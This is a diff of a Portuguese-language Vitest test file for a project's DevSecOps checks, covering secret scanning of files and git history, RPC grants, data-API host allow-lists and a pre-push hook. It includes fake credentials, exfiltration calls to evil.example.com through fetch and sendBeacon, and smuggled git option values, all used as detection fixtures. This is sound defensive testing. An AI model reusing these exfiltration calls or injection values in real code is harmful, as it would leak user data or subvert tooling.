@@ -1,12 +1,16 @@
 // Testes das verificações DevSecOps. Os "segredos" de exemplo são montados por concatenação para que
 // o próprio check-doc-secrets não acuse este arquivo (nenhum valor aqui é credencial real).
-import { describe, expect, it, vi } from "vitest"
-import { checkForbiddenTracked, parseAddedLines, rangeArgs, run as runSecrets, scanText, VOTE_CODE_LIST_THRESHOLD, ALLOW_MARKER } from "./check-doc-secrets.mjs"
+import { execFileSync } from "node:child_process"
+import { mkdtempSync, rmSync, symlinkSync, writeFileSync } from "node:fs"
+import { tmpdir } from "node:os"
+import { join, resolve } from "node:path"
+import { afterAll, describe, expect, it, vi } from "vitest"
+import { checkForbiddenTracked, parseAddedLines, rangeArgs, run as runSecrets, scanRange, scanText, VOTE_CODE_LIST_THRESHOLD, ALLOW_MARKER } from "./check-doc-secrets.mjs"
 import { allowedMethods, checkAll, checkEndpoint, envNames, isFunctionFile, run as runGrants } from "./rpc-grants-check.mjs"
 import { checkBundleConfig, checkClientSource, checkDataFlow, checkEnvExample, checkIgnored, checkPublicVoteCodes, checkServerSource, checkVoteHashes, gitIgnores, run as runDataApi } from "./data-api-check.mjs"
 import { evaluateAudit } from "./check-deps-audit.mjs"
-import { checkPushMatchesDisk, parsePushRefs, STEPS, summarize } from "./pre-push.mjs"
-import { report } from "./lib.mjs"
+import { checkPushMatchesDisk, parsePushRefs, run as runPrePush, STEPS, summarize } from "./pre-push.mjs"
+import { report, root, stripComments } from "./lib.mjs"
 
 const rules = (findings) => findings.map((f) => f.rule)
 const fake = (...parts) => parts.join("")
@@ -65,6 +69,37 @@ describe("check-doc-secrets", () => {
     expect(scanText("x", line)).toEqual([])
   })
 
+  it.each([
+    ["anotação de tipo", fake('const API_KEY: string = "abcd1234', 'efgh5678ijkl"')],
+    ["camelCase", fake('const youtubeToken = "abcd1234', 'efgh5678ijkl"')],
+    ["objeto snake_case", fake('{ api_key: "abcd1234', 'efgh5678ijkl" }')],
+    ["valor entre aspas com espaço", fake('DB_PASSWORD="minha senha ', 'forte 123"')],
+    ["# grudado no valor", fake("PASSWORD=ab#cdef", "ghij")],
+  ])("acusa segredo: %s", (_case, line) => {
+    expect(rules(scanText("x", line))).toEqual(["secret-assignment"])
+  })
+
+  it("acusa Bearer e credencial em URL de banco", () => {
+    expect(rules(scanText("x", fake('Authorization: "Bearer abcdefghij', 'klmnopqrstuv123"')))).toContain("bearer-token")
+    expect(rules(scanText("x", fake("postgres://user:", "senha123@db.example.com/app")))).toContain("url-credentials")
+  })
+
+  it("placeholder só vale exato: valor real que começa com example/your- é acusado", () => {
+    expect(scanText("x", "API_KEY=example")).toEqual([])
+    expect(scanText("x", "API_KEY=your-api-key")).toEqual([])
+    expect(rules(scanText("x", fake("API_KEY=example_real_", "key_abc123456")))).toEqual(["secret-assignment"])
+    expect(rules(scanText("x", fake("API_KEY=your-", "real-value-123456")))).toEqual(["secret-assignment"])
+  })
+
+  it("histórico: linha adicionada começando com '++' e caminho entre aspas", () => {
+    const patch = ["commit:a1", "diff --git a/x.md b/x.md", "--- a/x.md", "+++ b/x.md", "@@ -0,0 +2 @@", "+++ conteúdo que parece cabeçalho", "+segunda",
+      "diff --git \"a/caf\\303\\251.md\" \"b/caf\\303\\251.md\"", "--- /dev/null", "+++ \"b/caf\\303\\251.md\"", "@@ -0,0 +1 @@", "+nova"].join("\n")
+    expect(parseAddedLines(patch)).toEqual([
+      { commit: "a1", file: "x.md", lines: ["++ conteúdo que parece cabeçalho", "segunda"] },
+      { commit: "a1", file: "caf\\303\\251.md", lines: ["nova"] },
+    ])
+  })
+
   it("histórico: separa as linhas adicionadas por commit e arquivo, ignorando remoções", () => {
     const patch = ["commit:abc123", "diff --git a/R.md b/R.md", "--- a/R.md", "+++ b/R.md", "@@ -1 +1 @@", "-velha", "+nova", " contexto",
       "commit:def456", "diff --git a/x b/x", "--- a/x", "+++ /dev/null", "-apagada"].join("\n")
@@ -72,7 +107,9 @@ describe("check-doc-secrets", () => {
   })
 
   it("histórico: só aceita intervalos seguros (nada que vire opção do git)", () => {
-    expect(rangeArgs("abc123@new")).toEqual(["abc123", "--not", "--remotes"])
+    expect(rangeArgs("abc123@new:origin")).toEqual(["abc123", "--not", "--remotes=origin/*"])
+    expect(rangeArgs("abc123@all")).toEqual(["abc123"])
+    expect(() => rangeArgs("abc123@new:--all")).toThrow("intervalo inválido")
     expect(rangeArgs("a1b2..c3d4")).toEqual(["a1b2..c3d4"])
     expect(() => rangeArgs("--output=/tmp/x")).toThrow("intervalo inválido")
     expect(() => rangeArgs("a..b c")).toThrow("intervalo inválido")
@@ -96,6 +133,61 @@ describe("check-doc-secrets", () => {
   })
 })
 
+describe("check-doc-secrets: histórico num repositório Git real", () => {
+  const dir = mkdtempSync(join(tmpdir(), "devsecops-git-"))
+  afterAll(() => rmSync(dir, { recursive: true, force: true }))
+  const git = (...args) => execFileSync("git", ["-c", "user.name=t", "-c", "user.email=t@t", "-c", "commit.gpgsign=false", ...args], { cwd: dir, encoding: "utf8", stdio: ["ignore", "pipe", "pipe"] }).trim()
+  const key = fake("AIza", "R".repeat(35))
+  git("init", "-q", "-b", "main")
+  writeFileSync(join(dir, "README.md"), "base\n")
+  git("add", "-A"); git("commit", "-qm", "base")
+  const base = git("rev-parse", "HEAD")
+  writeFileSync(join(dir, "README.md"), `base\n${key}\n`)
+  git("commit", "-qam", "segredo")
+  writeFileSync(join(dir, "README.md"), "base\n")
+  git("commit", "-qam", "apaga")
+  const tip = git("rev-parse", "HEAD")
+
+  it("acha segredo adicionado e apagado depois (o arquivo atual está limpo)", () => {
+    expect(rules(scanRange(`${base}..${tip}`, dir))).toEqual(["google-api-key"])
+  })
+
+  it("branch nova: commit que só está em OUTRO remoto continua sendo varrido", () => {
+    git("update-ref", "refs/remotes/priv/main", tip)
+    expect(rules(scanRange(`${tip}@new:pub`, dir))).toEqual(["google-api-key"])
+    expect(scanRange(`${tip}@new:priv`, dir)).toEqual([])
+  })
+
+  it("acha segredo escrito na resolução de um merge", () => {
+    git("checkout", "-qb", "lado", base)
+    writeFileSync(join(dir, "lado.txt"), "lado\n")
+    git("add", "-A"); git("commit", "-qm", "lado")
+    git("checkout", "-q", "main")
+    git("merge", "-q", "--no-ff", "--no-commit", "lado")
+    writeFileSync(join(dir, "merge.txt"), `${key}\n`)
+    git("add", "-A"); git("commit", "-qm", "merge")
+    const merge = git("rev-parse", "HEAD")
+    expect(scanRange(`${tip}..${merge}`, dir).map((f) => f.file)).toEqual([expect.stringMatching(/:merge\.txt$/)])
+  })
+
+  it("commit remoto desconhecido: erro sugere git fetch", () => {
+    expect(() => scanRange(`${"9".repeat(40)}..${tip}`, dir)).toThrow("git fetch")
+  })
+})
+
+describe("execução direta por symlink", () => {
+  it("roda a verificação mesmo chamada por um caminho com symlink", () => {
+    const dir = mkdtempSync(join(tmpdir(), "devsecops-link-"))
+    try {
+      symlinkSync(root, join(dir, "repo"))
+      const out = execFileSync("node", [join(dir, "repo/scripts/devsecops/rpc-grants-check.mjs")], { cwd: root, encoding: "utf8" })
+      expect(out).toContain("rpc:grants-check")
+    } finally {
+      rmSync(dir, { recursive: true, force: true })
+    }
+  })
+})
+
 describe("rpc:grants-check", () => {
   const goodHandler = `
     export default async function handler(request, response) {
@@ -115,9 +207,18 @@ describe("rpc:grants-check", () => {
     expect(checkEndpoint("api/x.ts", source, grant)).toEqual([])
   })
 
-  it("só exige concessão de arquivo que a Vercel publica como função", () => {
-    expect(["api/a.ts", "api/x.test.ts", "api/_lib.ts", "api/x/_h.ts", "api/t.d.ts", "api/README.md", "api/d.json"].filter(isFunctionFile))
-      .toEqual(["api/a.ts", "api/x.test.ts"])
+  it("só exige concessão de arquivo que a Vercel publica como função (inclui Python, Go e Ruby)", () => {
+    expect(["api/a.ts", "api/x.test.ts", "api/_lib.ts", "api/x/_h.ts", "api/t.d.ts", "api/README.md", "api/d.json", "api/f.py", "api/g.go"].filter(isFunctionFile))
+      .toEqual(["api/a.ts", "api/x.test.ts", "api/f.py", "api/g.go"])
+    expect(rules(checkEndpoint("api/f.py", "def handler(): pass", grant))).toEqual(["unsupported-language"])
+  })
+
+  it("string com '*/*' ou '//' não esconde o resto do código (comentários removidos com cuidado)", () => {
+    const tricky = goodHandler.replace("fetch(url + apiKey)", `fetch(url, { headers: { Accept: "*/*" } }); console.log(apiKey) /** helper */`)
+    expect(rules(checkEndpoint("api/x.ts", tricky, grant))).toContain("secret-echo")
+    expect(stripComments(`const a = "a //b"; real() // c`)).toBe(`const a = "a //b"; real()     `)
+    expect(stripComments("const r = /\\/\\//g; y() // c")).toBe("const r = /\\/\\//g; y()     ")
+    expect(stripComments("const t = `x ${ {a:1}.a } // não` ; z()")).toBe("const t = `x ${ {a:1}.a } // não` ; z()")
   })
 
   it("deduz métodos e variáveis de ambiente do código", () => {
@@ -170,7 +271,6 @@ describe("data-api:check", () => {
     ["client-secret-env", "const { VITE_API_SECRET } = import.meta.env"],
     ["host-not-allowed", `fetch("https://evil.example.com/x")`],
     ["host-not-allowed", `fetch ("//evil.example.com/x")`],
-    ["host-not-allowed", `new URL("/x", "https://evil.example.com")`],
     ["host-not-allowed", `navigator.sendBeacon("https://evil.example.com", data)`],
     ["host-dynamic", "fetch(`https://${host}/x`)"],
   ])("navegador: acusa %s", (rule, source) => {
@@ -181,13 +281,21 @@ describe("data-api:check", () => {
     expect(checkClientSource("src/x.ts", "import.meta.env.BASE_URL + import.meta.env.DEV + import.meta.env.VITE_SITE_NAME")).toEqual([])
   })
 
-  it("navegador: link comum (href) não é consulta de rede; === não é atribuição", () => {
-    expect(checkClientSource("src/x.ts", `const a = "https://www.instagram.com/x"; if (el.innerHTML === y) {}; fetch("/api/episodes")`)).toEqual([])
+  it("navegador: link comum, window.open e new URL só para analisar não são consulta de rede; === não é atribuição", () => {
+    const source = `const a = "https://www.instagram.com/x"; if (el.innerHTML === y) {}; fetch("/api/episodes");
+      window.open("https://www.youtube.com/watch?v=1"); const u = new URL("https://www.youtube.com/@canal")`
+    expect(checkClientSource("src/x.ts", source)).toEqual([])
+  })
+
+  it("texto de interface com Delete/Update e interpolação não é SQL", () => {
+    expect(checkDataFlow("src/x.ts", "const a = `Delete ${name}?`; const b = `Update ${n} votos`; const c = `Selecione ${x} from lista`")).toEqual([])
+    expect(rules(checkDataFlow("api/x.ts", "q(`DELETE FROM votos WHERE id = ${id}`)"))).toEqual(["sql-interpolation"])
   })
 
   it("servidor: toda URL literal precisa ser de host aprovado, mesmo guardada em variável", () => {
     expect(rules(checkServerSource("api/x.ts", `const u = "https://evil.example.com"; fetch(u)`))).toEqual(["host-not-allowed"])
     expect(rules(checkServerSource("api/x.ts", "const u = `https://${host}/x`"))).toEqual(["host-dynamic"])
+    expect(rules(checkServerSource("api/x.ts", `new URL("/x", "https://evil.example.com")`))).toEqual(["host-not-allowed"])
     expect(checkServerSource("api/x.ts", `new URL("https://www.googleapis.com/youtube/v3/channels") // https://evil.example.com`)).toEqual([])
   })
 
@@ -284,16 +392,48 @@ describe("pre-push", () => {
   it("lê as refs do hook: branch existente, branch nova e remoção", () => {
     const zero = "0".repeat(40)
     const stdin = [`refs/heads/v3 ${"a".repeat(40)} refs/heads/v3 ${"b".repeat(40)}`, `refs/heads/nova ${"c".repeat(40)} refs/heads/nova ${zero}`, `(delete) ${zero} refs/heads/velha ${"d".repeat(40)}`, ""].join("\n")
-    const { pushed, ranges } = parsePushRefs(stdin)
+    const { pushed, ranges } = parsePushRefs(stdin, "origin")
     expect(pushed.map((p) => p.localRef)).toEqual(["refs/heads/v3", "refs/heads/nova"])
-    expect(ranges).toEqual([`${"b".repeat(40)}..${"a".repeat(40)}`, `${"c".repeat(40)}@new`])
+    expect(ranges).toEqual([`${"b".repeat(40)}..${"a".repeat(40)}`, `${"c".repeat(40)}@new:origin`])
+    expect(parsePushRefs(stdin, "https://example.com/repo.git").ranges[1]).toBe(`${"c".repeat(40)}@all`)
     ranges.forEach((r) => expect(() => rangeArgs(r)).not.toThrow())
   })
 
-  it("modo hook: reprova pasta suja e envio de commit que não é o HEAD", () => {
+  it("modo hook: reprova pasta suja e envio de branch que não é o HEAD", () => {
     const pushed = [{ localRef: "refs/heads/outra", localSha: "f".repeat(40) }]
     expect(checkPushMatchesDisk({ pushed, status: " M README.md\n", head: "e".repeat(40), commitOf: (sha) => sha })).toHaveLength(2)
     expect(checkPushMatchesDisk({ pushed, status: "", head: "f".repeat(40), commitOf: (sha) => sha })).toEqual([])
+  })
+
+  it("modo hook: tag num commit antigo não exige HEAD nem pasta limpa (só o histórico é varrido)", () => {
+    const pushed = [{ localRef: "refs/tags/v0", localSha: "1".repeat(40) }]
+    expect(checkPushMatchesDisk({ pushed, status: " M x\n", head: "2".repeat(40), commitOf: (sha) => sha })).toEqual([])
+  })
+
+  describe("run em modo hook (git e etapas injetados)", () => {
+    const quiet = () => {
+      vi.spyOn(console, "log").mockImplementation(() => {})
+      vi.spyOn(console, "error").mockImplementation(() => {})
+    }
+    const head = "a".repeat(40)
+    const fakeGit = (status = "") => (...args) => (args[0] === "status" ? status : args[1] === "HEAD" ? head : args[1].replace("^{commit}", ""))
+
+    it("só remoção de branch: aprova sem rodar nada", () => {
+      quiet()
+      const runStep = vi.fn(() => 0)
+      expect(runPrePush({ hook: true, stdin: `(delete) ${"0".repeat(40)} refs/heads/tmp ${"b".repeat(40)}\n`, remote: "origin", git: fakeGit(" M x"), runStep })).toBe(0)
+      expect(runStep).not.toHaveBeenCalled()
+    })
+
+    it("passa os intervalos ao check-doc-secrets e reprova se o escopo falhar", () => {
+      quiet()
+      const runStep = vi.fn(() => 0)
+      const stdin = `refs/heads/v3 ${head} refs/heads/v3 ${"b".repeat(40)}\n`
+      expect(runPrePush({ hook: true, stdin, remote: "origin", git: fakeGit(), runStep })).toBe(0)
+      expect(runStep).toHaveBeenCalledWith("check-doc-secrets", ["--", "--range", `${"b".repeat(40)}..${head}`])
+      expect(runStep).toHaveBeenCalledWith("typecheck", [])
+      expect(runPrePush({ hook: true, stdin, remote: "origin", git: fakeGit("?? novo.txt"), runStep })).toBe(1)
+    })
   })
 
   it("reprova se qualquer etapa falhar e lista quais", () => {
